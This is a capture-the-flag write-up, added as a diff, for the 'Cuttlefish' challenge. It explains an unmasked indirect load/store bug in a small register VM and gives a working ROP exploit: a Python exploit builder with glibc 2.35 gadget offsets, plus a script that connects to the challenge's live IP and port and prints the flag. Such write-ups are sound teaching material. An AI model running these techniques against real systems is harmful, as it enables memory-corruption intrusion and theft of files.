@@ -1,0 +1,117 @@
+================================================================================
+ CHALLENGE : Cuttlefish (100) - BYPASS CTF
+ GIVEN     : cuttlefish-handout.tar.gz -> cuttlefish (ELF x86-64 PIE, stripped),
+             libc.so.6 (glibc 2.35, Ubuntu), ld-linux-x86-64.so.2
+ SERVICE   : nc 20.207.193.56 9103
+ FLAG      : BYPASS_CTF{ink_vm_r4w_curs0r_oob_st4ck_r0p_f93cff54}
+================================================================================
+
+SUMMARY
+-------
+The service reads a 4-byte little-endian length then that many bytes of a "program"
+(max 0x800) and runs it on a tiny register VM, then prints "done.". A seccomp
+filter (default KILL) allows: read,write,open,openat,close,lseek,fstat,newfstatat,
+mmap,munmap,brk,exit,exit_group,rt_sigreturn. There is NO open/syscall opcode in
+the VM, so the flag (/flag.txt) must be read by hijacking control flow (ROP).
+
+THE VM (opcodes, byte = index+0x10)
+-----------------------------------
+8 registers reg[0..7] at [rsp+0..0x38]; 32 memory cells mem[0..31] at
+[rsp+0x40 + i*8]. Instructions:
+  0x10 IMM  d, imm64         reg[d]=imm           (10 bytes)
+  0x11 MOV  a, b             reg[a]=reg[b]
+  0x12 ADD  a, b             reg[a]+=reg[b]
+  0x13 SUB  a, b             reg[a]-=reg[b]
+  0x14 XOR  a, b             reg[a]^=reg[b]
+  0x20 LOADm  a, i           reg[a]=mem[i & 31]
+  0x21 STOREm i, b           mem[i & 31]=reg[b]
+  0x30 LOADind  a, b         reg[a]=mem[reg[b]]   <-- reg[b] NOT masked
+  0x31 STOREind a, b         mem[reg[a]]=reg[b]   <-- reg[a] NOT masked
+  0x40 OUT a                 write(1,&reg[a],8)
+  0x41 IN  a                 read(0,&reg[a],8)
+
+VULN
+----
+LOADm/STOREm mask the index to 0..31, but LOADind/STOREind use the FULL 64-bit
+register value as the index (address = rsp + 0x40 + reg*8). Because mem[] lives on
+the interpreter's own stack frame, this is an arbitrary read/write relative to the
+live stack - we can read saved return addresses, canary, PIE/libc leaks, and
+overwrite the interpreter's return address with a ROP chain, using plain IMM
+constants.
+
+STACK MAP (interpreter frame; dump mem[30..200] to confirm)
+  mem[33] = stack canary
+  mem[36] = program-buffer address (malloc(0x800)) -> our bytes live here; we put
+            "/flag.txt" and the read buffer there (absolute address known at runtime)
+  mem[39] = return address into main (PIE_base + 0x1761)
+  mem[45] = main's return into libc -> libc_base = mem[45] - 0x29d90
+
+glibc-2.35 gadgets (exec range 0x28000..0x1bc281), offsets from libc_base:
+  pop rdi; ret           0x2a3e5
+  pop rsi; ret           0x2be51
+  pop rdx; pop rbx; ret   0x90399   (plain "pop rdx;ret" is in a non-exec segment)
+  pop rax; ret           0x45e40
+  syscall; ret           0x91206
+
+PLAN
+----
+1. r2 = libc_base = mem[45] - 0x29d90      (SUB with IMM)
+2. r4 = program buffer = mem[36]           (string + read buffer live here)
+3. r5 = &"/flag.txt" = r4 + 0x700 ; r6 = buffer = r4 + 0x500
+4. STOREind writes a ROP chain over return slot mem[39] and up (canary at mem[33] is
+   below, untouched):  open("/flag.txt",0,0); read(fd,buf,100); write(1,buf,100); exit
+5. Append "/flag.txt\0" at offset 0x700 of the program.
+On HALT the interpreter epilogue checks the (intact) canary, pops saved regs, `ret`s
+into our chain. The remote wrapper keeps extra inherited fds open, so the flag opens
+as fd 6 (sweep 3..6 if needed).
+
+REPRODUCE  (WSL/Linux + python3; cf.py talks to the remote)
+    python3 - <<'PY'
+    import cf, socket, struct, time, re
+    P = cf.build_exploit("/flag.txt", fd=6)
+    s = socket.create_connection(("20.207.193.56",9103), timeout=15)
+    s.sendall(struct.pack("<I",len(P))+P); time.sleep(2); s.settimeout(7)
+    buf=b""
+    try:
+        while True:
+            c=s.recv(4096)
+            if not c: break
+            buf+=c
+    except: pass
+    print(re.search(rb"BYPASS_CTF\{[^}]*\}", buf).group().decode())
+    PY
+
+--- cf.py (assembler + exploit builder) ---
+import struct, os
+def IMM(d,v): return bytes([0x10,d])+struct.pack('<q',v & ((1<<64)-1))
+def MOV(a,b): return bytes([0x11,a,b])
+def ADD(a,b): return bytes([0x12,a,b])
+def SUB(a,b): return bytes([0x13,a,b])
+def LOADind(a,b): return bytes([0x30,a,b])     # reg[a]=mem[reg[b]]
+def STOREind(a,b): return bytes([0x31,a,b])    # mem[reg[a]]=reg[b]
+def OUT(a): return bytes([0x40,a])
+G={'rdi':0x2a3e5,'rsi':0x2be51,'rdxrbx':0x90399,'rax':0x45e40,'sys':0x91206}
+STROFF=0x700; BUFOFF=0x500
+def build_exploit(path="/flag.txt", fd=6):
+    P  = IMM(1,45)+LOADind(2,1)+IMM(3,0x29d90)+SUB(2,3)   # r2 = libc_base
+    P += IMM(1,36)+LOADind(4,1)                           # r4 = program buffer
+    P += IMM(5,STROFF)+ADD(5,4)                           # r5 = &"/flag.txt"
+    P += IMM(6,BUFOFF)+ADD(6,4)                           # r6 = read buffer
+    def C(slot,c):  return IMM(1,slot)+IMM(0,c)+STOREind(1,0)
+    def Gd(slot,o): return IMM(1,slot)+IMM(0,o)+ADD(0,2)+STOREind(1,0)
+    def R(slot,r):  return IMM(1,slot)+MOV(0,r)+STOREind(1,0)
+    seq=[]; s=39
+    def add(k,v):
+        nonlocal s; seq.append((s,k,v)); s+=1
+    add('g',G['rdi']); add('str',0); add('g',G['rsi']); add('c',0)
+    add('g',G['rdxrbx']); add('c',0); add('c',0); add('g',G['rax']); add('c',2); add('g',G['sys'])
+    add('g',G['rdi']); add('c',fd); add('g',G['rsi']); add('buf',0)
+    add('g',G['rdxrbx']); add('c',100); add('c',0); add('g',G['rax']); add('c',0); add('g',G['sys'])
+    add('g',G['rdi']); add('c',1); add('g',G['rsi']); add('buf',0)
+    add('g',G['rdxrbx']); add('c',100); add('c',0); add('g',G['rax']); add('c',1); add('g',G['sys'])
+    add('g',G['rdi']); add('c',0); add('g',G['rax']); add('c',60); add('g',G['sys'])
+    for slot,k,v in seq:
+        P += {'c':lambda:C(slot,v),'g':lambda:Gd(slot,v),'str':lambda:R(slot,5),'buf':lambda:R(slot,6)}[k]()
+    assert len(P)<STROFF, len(P)
+    P += b"\x00"*(STROFF-len(P)) + path.encode() + b"\x00"
+    return P
